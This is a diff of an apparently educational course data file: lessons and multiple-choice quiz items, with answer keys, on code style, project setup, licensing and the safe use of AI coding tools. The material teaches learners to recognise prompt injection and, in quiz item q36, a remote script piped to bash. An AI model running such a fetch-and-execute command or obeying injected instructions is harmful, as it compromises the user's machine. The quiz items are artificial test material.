-    {id:"t2u10-cp11", lesson:"t2u10-l12", level:3, q:"Lena wants to try a coding agent on her project. Her `config.py` contains her real API key, written straight into the code. What should she change first?", options:[{t:"Nothing, because the agent will ask before it uses the key", why:"Agents can read any file they have access to. Asking before some actions doesn’t keep a secret out of what they read."}, {t:"Rename the variable from `KEY` to `SECRET_KEY`", why:"A new name doesn’t hide the value. The key is still in the file."}, {t:"Start the agent in her home folder so it has everything it needs", why:"That widens what it can read, including private files. Start it in the project folder only."}, {t:"Move the key into an environment variable or ignored `.env`", ok:true, why:"An agent can read any file it has access to, and what it reads may go to the provider. Keep secrets out of the files it will open, and start it in the project folder only."}]},
+    {id:"t2u10-cp11", lesson:"t2u10-l12", level:3, q:"Lena wants to try a coding agent on her project. Her `config.py` contains her real API key, written straight into the code. What should she change first?", options:[{t:"Nothing, because the agent will ask before it uses the key", why:"Agents can read any file they have access to. Asking before some actions doesn’t keep a secret out of what they read."}, {t:"Rename the variable from `KEY` to `SECRET_KEY`", why:"A new name doesn’t hide the value. The key is still in the file."}, {t:"Start the agent in her home folder so it has everything it needs", why:"That widens what it can read, including private files. Start it in the project folder only."}, {t:"Move the key out of the code, into an environment variable", ok:true, why:"An agent can read any file it has access to, and what it reads may go to the provider. Keep secrets out of the files it will open, and start it in the project folder only."}]},
     {id:"t2u10-cp12", lesson:"t2u10-l11", level:2, q:"An AI tool writes sign-up code that accepts only names made of the letters A to Z. Adébáyò Okoro and Seán O’Neil are both told their names are invalid. What does this show?", options:[{t:"The users typed their names wrongly", why:"Their names are correct. The code makes a false assumption about what names look like."}, {t:"Bias from training data: it assumes names use only the letters A to Z", ok:true, why:"Models learn from existing code, blind spots included. Test generated code with real names, including accents and apostrophes."}, {t:"Names with accents can’t be stored in files on most computers", why:"UTF-8 stores every writing system. The limit is in the generated check, not in the computer."}, {t:"A linter would have caught this automatically", why:"Linters catch slips such as unused imports. A wrong assumption about names needs tests and human review."}]}
   ],
   codex:[
@@ -1446,10 +1446,10 @@ ICA.addUnit({
      ],
      pro:[
       "Name length should track scope: a loop counter used for two lines can be `i`; a module-level constant used across files deserves a full, specific name. Names in a public interface (function names and parameters others call) are hardest to change later, so spend the most care there.",
-      "Python treats a leading underscore (`_helper`) as a convention for “internal; not part of the public interface”, and tools such as `from module import *` skip such names. A trailing underscore (`class_`) is the conventional way to avoid clashing with a keyword.",
+      "Python treats a leading underscore (`_helper`) as a convention for “internal; not part of the public interface”, and `from module import *` skips such names. A trailing underscore (`class_`) is the conventional way to avoid clashing with a keyword.",
       "Boolean parameters often hide meaning at the call site: `send(report, True)` says nothing. Python’s keyword arguments fix this: `send(report, urgent=True)`. You can force keywords with a bare `*` in the definition: `def send(report, *, urgent=False)`.",
       "PEP 8 itself gives precedence to consistency within an existing project: if a codebase already uses a different convention, follow it rather than mixing styles in one file.",
-      "Names also form a project’s vocabulary. Using the same words as the people the software is for (a club’s “members”, “fixtures” and “subs”) makes conversations between users and programmers clearer, and makes bug reports easier to map onto code. When the meaning of something changes, rename it: a misleading name is a small, permanent tax on every future reader."
+      "Names also form a project’s vocabulary. Using the same words as the people the software is for (a club’s “members”, “games” and “dues”) makes conversations between users and programmers clearer, and makes bug reports easier to map onto code. When the meaning of something changes, rename it: a misleading name is a small, permanent tax on every future reader."
      ]
     },
     related:["readable-code","comments-docs","formatters-linters"],
@@ -1553,7 +1553,7 @@ ICA.addUnit({
     summary:"A conventional layout, a README that a stranger can follow, and a .gitignore that keeps out generated files and secrets make a project easy to use and safe to share.",
     levels:{
      starter:[
-      "When someone opens your project folder, they should understand it in a minute. A few shared conventions make that possible:",
+      "When someone opens your project folder, they should understand it quickly. A few shared conventions make that possible:",
       {list:["`README.md`: what it is and how to use it.","`LICENSE`: what others may do with it.","`requirements.txt` (Python) or `package.json` (JavaScript): what it needs.","`.gitignore`: what Git should leave out.","The program and its tests, side by side in a small project."]},
       "The **README** is the front door. It answers: What does this do? How do I set it up? How do I run it? How do I test it? What settings does it need? What’s the license?",
       "The test of a README: could a classmate get the project running without asking you anything?",
@@ -1565,7 +1565,7 @@ ICA.addUnit({
       "Keeping the program and its tests side by side lets `test_planner.py` say `from planner import …` with no extra setup. Bigger projects move code into `src/` and tests into `tests/`; that layout needs the code to be installed or imported by its package path (see Pro).",
       "A starting `.gitignore` for Python: `.venv/`, `__pycache__/`, `.env`. For JavaScript, add `node_modules/`. Check it with `git status` (ignored items don’t appear) and `git check-ignore -v FILE` (shows which rule matches). A file Git already tracks must be removed from the index with `git rm --cached FILE` before the ignore rule applies.",
       "Commit a `.env.example` listing each setting’s name with a fake value, and explain in the README how to set the real ones.",
-      "Use lower-case names without spaces for files and folders; they’re easier to type in a terminal and behave the same on every operating system. Keep outputs out of input folders so a script can never overwrite its own data.",
+      "Use lowercase names without spaces for files and folders; they’re easier to type in a terminal and behave the same on every operating system. Keep outputs out of input folders so a script can never overwrite its own data.",
       "A good README, in order: a one-line description; requirements (“Python 3.12 or later”); set-up commands for each operating system that differs; how to run it, with an example; how to run the tests; settings and where to get them (never real values); license. Short is fine; missing steps are not.",
       "Try the README yourself in a fresh clone of the repository before sharing it: it’s the quickest way to find a forgotten step."
      ],
@@ -1640,7 +1640,7 @@ ICA.addUnit({
       "Creative Commons licenses such as CC BY suit writing, images and data, not software; Creative Commons itself advises against them for code, CC0 aside.",
       "choosealicense.com, run by GitHub, compares licenses in plain words and gives the full text. GitHub can add a LICENSE file from a template when you create a repository.",
       "Applying a license: add the full license text as `LICENSE` in the top folder (fill in the year and your name where the text asks), mention it in the README, and, for packages, put its identifier in the project metadata. GitHub then shows the license on the repository page.",
-      "Choosing, in short: want maximum reuse with minimal fuss? MIT. Want improvements to stay open? GPLv3. Want to give it away completely? CC0 or the Unlicense. Want no reuse at all? No license, but say so in the README so people don’t guess.",
+      "Choosing, in short: for the widest reuse with the fewest conditions, choose MIT. To keep improvements open, choose GPLv3. To give the code away completely, choose CC0 or the Unlicense. If you want no reuse at all, use no license, but say so in the README so people don’t have to guess.",
       "Changing license later is possible for your own code, but versions already released under the old license stay available under it."
      ],
      pro:[
@@ -1658,14 +1658,14 @@ ICA.addUnit({
     summary:"Chat assistants, in-editor completions and coding agents use large language models to explain, write and change code; they are often helpful and sometimes confidently wrong.",
     levels:{
      starter:[
-      "AI coding tools use **large language models**, programs trained on huge amounts of text and code, to help you program. Three broad kinds:",
+      "AI coding tools use **large language models**, programs trained on huge amounts of text and code, to help you program. There are three broad kinds:",
       {list:["**Chat assistants** answer questions in a chat app or web page and write code you copy.","**Suggestions in a code editor** offer the next lines as you type; you accept or ignore them.","**Coding agents** take a task, then read and edit your files and run commands themselves, usually asking permission first."]},
       "They’re good at common, well-documented tasks and at explaining errors. They can also invent functions or packages, use outdated versions, and miss what you actually meant.",
       {key:"Treat AI output like code from a helpful stranger: useful, and never trusted without checking."},
       "Products, names, prices and free plans change quickly, so this entry names none. Check a provider’s own pages for what a tool costs and how it handles your data."
      ],
      builder:[
-      "How they work, simply: the model predicts likely next text given its **context**: your prompt, the conversation, and any files the tool includes. It doesn’t run code before answering unless it’s an agent with tools. Its knowledge has a cut-off date.",
+      "How they work, simply: the model predicts likely next text given its **context**: your prompt, the conversation, and any files the tool includes. It doesn’t run code before answering unless the tool lets it, as agents and some chat assistants do. Its knowledge has a cut-off date, unless the tool can look things up.",
       "Prompt well:",
       {list:["**Context**: language and version, your level, the relevant code and the full error message.","**Constraints**: what it must or mustn’t do (“standard library only”, “don’t rename functions”).","**Examples**: inputs with expected outputs.","**Ask for explanations** and work in small steps."]},
       "Then review: read every line, look up unfamiliar functions in official documentation, run tests (edge cases included), and make sure you can explain it before you keep it.",
@@ -1719,7 +1719,7 @@ ICA.addUnit({
      starter:[
       "AI coding tools bring a few new risks:",
       {list:["**Privacy**: what you paste is usually sent to the provider. Never paste secrets or other people’s personal data.","**Invented packages**: tools sometimes suggest packages that don’t exist. Attackers can register those names with harmful code (“slopsquatting”). Check a package on pypi.org or npmjs.com before installing it.","**Prompt injection**: a coding agent may follow instructions hidden in files or web pages it reads. Read every command before approving it.","**Rules**: schools, employers and open-source projects have policies on AI use and disclosure. Find and follow them."]},
-      {key:"Clean prompt, checked packages, reviewed commands, honest credit."},
+      {key:"Keep secrets out of your prompts, check every package, review every command, and say honestly when AI helped."},
       "None of this is a reason to avoid the tools; it’s the same care you’d take with code from any stranger on the internet."
      ],
      builder:[
@@ -1805,7 +1805,7 @@ ICA.addUnit({
      {t:"Reinstall Python", why:"Nothing is wrong with Python; the message points to a name in her code."}
    ]},
    {id:"t2u10-q06", lesson:"t2u10-l6", level:3, q:"Kenji’s report script has two functions that each calculate tax with the same formula. His manager says tax rules for reports and invoices may soon differ. Should he merge them into one function?", options:[
-     {t:"Probably not yet: they may need to change separately", ok:true, why:"Merging could couple things that aren’t really the same. DRY is about shared knowledge. If the two rules are about to diverge, they’re not the same knowledge."},
+     {t:"Probably not yet: they may need to change separately", ok:true, why:"Merging could tie together things that aren’t really the same. DRY is about shared knowledge. If the two rules are about to change in different ways, they’re not the same knowledge."},
      {t:"Yes, always: DRY means identical code must be merged", why:"Look-alike code that changes for different reasons is often better kept separate."},
      {t:"Yes, because functions run faster when there are fewer of them", why:"The number of functions doesn’t meaningfully affect speed; the question is about change."},
      {t:"No, because functions should never call other functions", why:"Functions calling functions is normal and good. The question is whether the two rules are one and the same."}
@@ -1928,7 +1928,7 @@ ICA.addUnit({
      {t:"It can only suggest the next line of your code", why:"That describes suggestions in a code editor."}
    ]},
    {id:"t2u10-q26", lesson:"t2u10-l4", level:2, q:"Which prompt is most likely to get useful code?", options:[
-     {t:"“Python 3.12, beginner. Write `clean_phone(text)` that removes spaces and dashes. Example: `\"07-12 34\"` → `\"071234\"`. Standard library only; explain each line.”", ok:true, why:"It has context, constraints, an example and a request to explain."},
+     {t:"“Python 3.12, beginner. Write `clean_phone(text)` that removes spaces and dashes. Example: `\"07-12 34\"` gives `\"071234\"`. Standard library only; explain each line.”", ok:true, why:"It has context, constraints, an example and a request to explain."},
      {t:"“phone function pls”", why:"No language, no behavior, no example: the tool has to guess."},
      {t:"“Write the best possible phone code ever”", why:"Enthusiasm isn’t information. What should the function do?"},
      {t:"“Fix my code” with no code attached", why:"The tool can’t see code you haven’t included."}
@@ -1936,7 +1936,7 @@ ICA.addUnit({
    {id:"t2u10-q27", lesson:"t2u10-l11", level:1, q:"An AI tool uses `statistics.middle()` in its answer. Ana has never heard of it. What should she do?", options:[
      {t:"Check the official docs for the `statistics` module", ok:true, why:"The docs confirm whether it exists in her version. (In fact the function she probably needs is `statistics.median()`.)"},
      {t:"Trust it: the tool wouldn’t mention a function that doesn’t exist", why:"Invented function names are a known failure of AI tools."},
-     {t:"Install a package called `middle`", why:"Installing an unknown package based on a guess is risky (Lesson 5)."},
+     {t:"Install a package called `middle`", why:"Installing an unknown package based on a guess is risky (Lesson 11)."},
      {t:"Ask the same tool “are you sure?” and accept the answer", why:"Asking again may help, but the tool can be confidently wrong twice. The documentation is the reliable check."}
    ]},
    {id:"t2u10-q28", lesson:"t2u10-l11", level:2, q:"In the review loop (ask, read, test, understand, keep), what should happen if a test fails?", options:[
@@ -1951,7 +1951,7 @@ ICA.addUnit({
      {t:"Deleting assertions is a normal way to fix bugs", why:"It hides bugs; it doesn’t fix them."},
      {t:"Git must have corrupted the file", why:"The diff shows exactly what changed. The agent made that change."}
    ]},
-   {id:"t2u10-q30", lesson:"t2u10-l4", level:3, q:"Kenji has been stuck on a loop exercise for 20 minutes. Which request to an AI tool best protects his learning?", options:[
+   {id:"t2u10-q30", lesson:"t2u10-l4", level:3, q:"Kenji has been stuck on a loop exercise for a long time. Which request to an AI tool best protects his learning?", options:[
      {t:"“Here is my loop. Give me a hint about why it stops early, not the answer.”", ok:true, why:"He keeps doing the thinking and gets unstuck. A hint teaches; a finished answer skips the practice."},
      {t:"“Write the whole exercise for me.”", why:"The exercise would be done, but he would have practiced only asking."},
      {t:"“Write it in as few lines as possible.”", why:"A shorter answer is still someone else’s answer, and often harder to learn from."},
@@ -1985,7 +1985,7 @@ ICA.addUnit({
    {id:"t2u10-q35", lesson:"t2u10-l12", level:1, q:"What is prompt injection?", options:[
      {t:"Hidden instructions in text an AI tool reads", ok:true, why:"They aim to make it do something the user didn’t ask for. For coding agents, the text can be a README, code comment, issue or web page."},
      {t:"Typing a very long prompt", why:"Length isn’t the issue; hidden, hostile instructions are."},
-     {t:"Injecting Python code into a prompt to make it run faster", why:"That isn’t a thing. Prompt injection is an attack on the AI tool’s instructions."},
+     {t:"Injecting Python code into a prompt to make it run faster", why:"No such technique exists. Prompt injection is an attack on the AI tool’s instructions."},
      {t:"A way to install packages through a chat", why:"Unrelated to package installation."}
    ]},
    {id:"t2u10-q36", lesson:"t2u10-l12", level:3, q:"Dmitri’s agent, working in a cloned repository, asks to run `curl -s https://setup.example.org/x.sh | bash` “to finish setup”. The README never mentions it. What should he do?", options:[
@@ -2001,7 +2001,7 @@ ICA.addUnit({
      {t:"Use a personal account so his employer doesn’t see", why:"That may break his contract or data protection law."}
    ]},
    {id:"t2u10-q38", lesson:"t2u10-l5", level:2, q:"Which statement about the copyright status of AI-generated code is most accurate?", options:[
-     {t:"It varies between countries and is unsettled in places", ok:true, why:"Tools’ terms and the licenses of any reproduced code also matter. That’s why the lesson treats it as orientation, not legal advice."},
+     {t:"It varies between countries and is unsettled in places", ok:true, why:"Tools’ terms and the licenses of any reproduced code also matter. That’s why the lesson treats it as general guidance, not legal advice."},
      {t:"AI-generated code is always public domain, everywhere in the world", why:"No single rule applies everywhere."},
      {t:"The AI tool owns all code it generates", why:"Tool terms usually address this, and rarely in that way; it also depends on the law."},
      {t:"Licenses never apply to AI output", why:"If a tool reproduces licensed code, that license can still matter."}
@@ -2013,7 +2013,7 @@ ICA.addUnit({
      {t:"Assume all courses have the same rule", why:"Rules differ between courses; she should check each one."}
    ]},
    {id:"t2u10-q40", lesson:"t2u10-l11", level:2, q:"Which quick check would catch the most common hidden problem in an AI-generated sign-up form?", options:[
-     {t:"Fill it in using only the Tab key and Enter, and check each field has a label", ok:true, why:"Generated forms often look right but miss labels and keyboard use. This check finds both in a minute."},
+     {t:"Fill it in using only the Tab key and Enter, and check each field has a label", ok:true, why:"Generated forms often look right but miss labels and keyboard use. This check finds both quickly."},
      {t:"Check that the colors look nice", why:"A matter of taste. Missing labels and keyboard access are what lock people out."},
      {t:"Check the file size", why:"File size isn’t the problem for a simple form."},
      {t:"Check that the browser opens it", why:"Browsers open almost any HTML. A page can open and still be unusable for some people."}
@@ -2133,7 +2133,7 @@ ICA.addUnit({
      {t:"Only the person who wrote the function", why:"The writer benefits later too, but it is written for anyone who uses the function."},
      {t:"The linter, which needs it to work", why:"Linters work without docstrings."}
    ]},
-   {id:"t2u10-q60", lesson:"t2u10-l7", level:3, q:"Oluwaseun’s comment says `# Round up to the next whole hour`, but the code uses `round(hours)`, which rounds to the nearest. The venue charges for every started hour. What should he do?", options:[
+   {id:"t2u10-q60", lesson:"t2u10-l7", level:3, q:"Oluwaseun’s comment says `# Round up to the next whole hour`, but the code uses `round(hours)`, which rounds to the nearest whole number. The venue charges for every started hour. What should he do?", options:[
      {t:"Fix the code, because the comment states the real rule", ok:true, why:"The rule (charge every started hour) means rounding up, so the code is wrong here. Then the code and the comment agree."},
      {t:"Change the comment to match the code", why:"That would make them agree on the wrong rule. Check the real rule first."},
      {t:"Delete the comment, because comments go out of date", why:"This comment records a real rule. The code needs fixing, not the comment."},
@@ -2151,16 +2151,16 @@ ICA.addUnit({
      {t:"Ages can be negative", why:"They can’t. The check itself is sensible; the tool is wrong."},
      {t:"Asserts only work inside test files", why:"`assert` works in any Python file."}
    ]},
-   {id:"t2u10-q63", lesson:"t2u10-l3", level:2, q:"On Windows 10, why does the lesson save the package list with `python -m pip freeze | Out-File -Encoding ascii requirements.txt` instead of `>`?", options:[
+   {id:"t2u10-q63", lesson:"t2u10-l3", level:2, q:"On Windows 10 or 11, why does the lesson save the package list with `python -m pip freeze | Out-File -Encoding ascii requirements.txt` instead of `>`?", options:[
      {t:"In Windows PowerShell 5.1, `>` saves the file as UTF-16, which Git shows as unreadable binary data", ok:true, why:"`Out-File -Encoding ascii` saves plain text, which Git and pip both read well."},
      {t:"`>` doesn’t work on Windows at all", why:"It works, but the file it makes is in a format Git treats as binary."},
      {t:"`Out-File` installs the packages too", why:"It only writes text into a file."},
      {t:"ASCII files are smaller, so pip installs faster", why:"Size isn’t the reason. The file format is."}
    ]},
    {id:"t2u10-q64", lesson:"t2u10-l8", level:1, q:"Which line already follows PEP 8’s layout rules?", options:[
-     {t:"`total = price * (1 + tax_rate)`", ok:true, why:"Spaces around `=` and `*`, no spaces just inside the brackets."},
+     {t:"`total = price * (1 + tax_rate)`", ok:true, why:"Spaces around `=` and `*`, no spaces just inside the parentheses."},
      {t:"`total=price*(1+tax_rate)`", why:"PEP 8 wants spaces around `=` and math signs."},
-     {t:"`total = price * ( 1 + tax_rate )`", why:"No spaces just inside brackets."},
+     {t:"`total = price * ( 1 + tax_rate )`", why:"No spaces just inside parentheses."},
      {t:"`total =price* (1+ tax_rate)`", why:"The spaces are uneven. A formatter would make them consistent."}
    ]},
    {id:"t2u10-q65", lesson:"t2u10-l8", level:1, q:"Ruff prints `lint_me.py:1:8: F401 [*] \`os\` imported but unused`. What does `[*]` mean?", options:[
